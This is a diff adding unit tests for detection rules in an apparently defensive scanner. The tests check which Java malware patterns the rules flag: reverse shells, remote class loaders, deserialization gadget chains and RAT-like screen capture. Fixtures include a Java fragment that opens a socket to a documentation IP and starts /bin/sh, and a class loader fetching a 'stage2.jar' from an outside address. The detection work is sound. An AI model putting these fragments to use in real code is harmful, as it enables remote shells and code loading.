@@ -671,3 +671,57 @@ test('JS_Obfuscated_Payload: the sink, not a blocker\'s quoted copy of it', () =
   assert.ok(fired('eval(unescape(p))', 'js').has('JS_Obfuscated_Payload'));
   assert.ok(fired('setTimeout(String.fromCharCode.apply(null, a))', 'js').has('JS_Obfuscated_Payload'));
 });
+
+// A JAR's YARA input: per class, its name, the methods it calls and
+// declares, then its literal strings; each class starts with a U+001E
+// line, each item ends in U+001F (JarRenderer.yaraLines). A Java rule
+// that names a construct finds its pieces in one class.
+const jarText = (...classes) => classes.map(items => '\x1e\n' + items.map(i => i + '\x1f\n').join('')).join('') + '\x1e\n';
+
+test('Java_Reverse_Shell: socket, shell and both streams in one class, not across a library', () => {
+  const shell = ['a/Rs', 'java/net/Socket.<init>', 'java/net/Socket.getInputStream', 'java/lang/ProcessBuilder.start',
+    'java/lang/Process.getInputStream', '/bin/sh'];
+  assert.ok(fired(jarText(shell), 'jar').has('Java_Reverse_Shell'));
+  // The same calls split over two classes: a socket client and a process runner.
+  const split = jarText(['a/Net', 'java/net/Socket.<init>', 'java/net/Socket.getInputStream'],
+    ['a/Run', 'java/lang/ProcessBuilder.start', 'java/lang/Process.getInputStream', '/bin/sh']);
+  assert.ok(!fired(split, 'jar').has('Java_Reverse_Shell'));
+  // The words anywhere (the old rule fired on aws-sdk, hadoop, checkstyle, jython).
+  assert.ok(!fired(jarText(['a/B', 'Socket', 'Runtime', 'exec', 'InputStream', 'cmd.exe']), 'jar').has('Java_Reverse_Shell'));
+  // Java source keeps the source form.
+  const src = 'Socket s = new Socket("192.0.2.1", 4444);\nProcess p = new ProcessBuilder("/bin/sh").start();\np.getInputStream();\n';
+  assert.ok(fired(src, 'plaintext').has('Java_Reverse_Shell'));
+});
+
+test('Java_Command_Execution and Java_Network_RAT need their pieces in one class', () => {
+  assert.ok(fired(jarText(['a/B', 'java/lang/Runtime.exec', 'cmd /c']), 'jar').has('Java_Command_Execution'));
+  assert.ok(!fired(jarText(['a/B', 'java/lang/Runtime.exec'], ['a/C', 'cmd /c']), 'jar').has('Java_Command_Execution'));
+  const rat = ['a/Spy', 'java/awt/Robot.createScreenCapture', 'java/net/Socket.getOutputStream'];
+  assert.ok(fired(jarText(rat), 'jar').has('Java_Network_RAT'));
+  // plantuml, pdfbox-app, bsh: a Robot in a GUI class, a socket in a server class.
+  assert.ok(!fired(jarText(['a/Gui', 'java/awt/Robot.createScreenCapture', 'java/awt/Toolkit.getSystemClipboard'],
+    ['a/Server', 'java/net/ServerSocket.accept', 'java/net/Socket.getOutputStream']), 'jar').has('Java_Network_RAT'));
+});
+
+test('Java_Remote_ClassLoader and Java_Deserialization_Gadgets: one class builds it', () => {
+  assert.ok(fired(jarText(['a/L', 'java/net/URLClassLoader.<init>', 'http://198.51.100.7/stage2.jar']), 'jar').has('Java_Remote_ClassLoader'));
+  assert.ok(!fired(jarText(['a/L', 'java/net/URLClassLoader.<init>'], ['a/Doc', 'https://repo.example.org/lib.jar']), 'jar').has('Java_Remote_ClassLoader'));
+  assert.ok(fired(jarText(['a/L', 'a/L$1.defineClass', 'javax/crypto/Cipher.doFinal']), 'jar').has('Java_Remote_ClassLoader'));
+  const chain = ['y/CC5', 'org/apache/commons/collections/functors/InvokerTransformer.<init>',
+    'org/apache/commons/collections/functors/ChainedTransformer.<init>', 'org/apache/commons/collections/map/LazyMap.decorate'];
+  assert.ok(fired(jarText(chain), 'jar').has('Java_Deserialization_Gadgets'));
+  // jackson's and fastjson's blocklists name the classes as strings.
+  assert.ok(!fired(jarText(['j/SubTypeValidator', 'org.apache.commons.collections.functors.InvokerTransformer',
+    'org.apache.commons.collections.functors.ChainedTransformer', 'com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl']), 'jar').has('Java_Deserialization_Gadgets'));
+});
+
+test('Java agents, script engines and obfuscator words are listed, not rated', () => {
+  const agentRules = YaraEngine.scan(utf8('Premain-Class: a.Agent\njava/lang/instrument/Instrumentation.addTransformer\n'), rules, { context: { formatTag: 'jar' } });
+  const agent = Array.from(agentRules).find(r => r.ruleName === 'Java_Agent_Instrumentation');
+  assert.ok(agent);
+  const def = rules.find(r => r.name === 'Java_Agent_Instrumentation');
+  assert.equal(def.meta.severity, 'info');
+  // "imballatori" is Italian for packers (Create's lang files), not Allatori.
+  assert.ok(!fired('Questo funziona anche con gli imballatori.', 'jar').has('Java_Obfuscation_Allatori'));
+  assert.ok(fired(jarText(['a/a', 'ALLATORIxDEMO']), 'jar').has('Java_Obfuscation_Allatori'));
+});
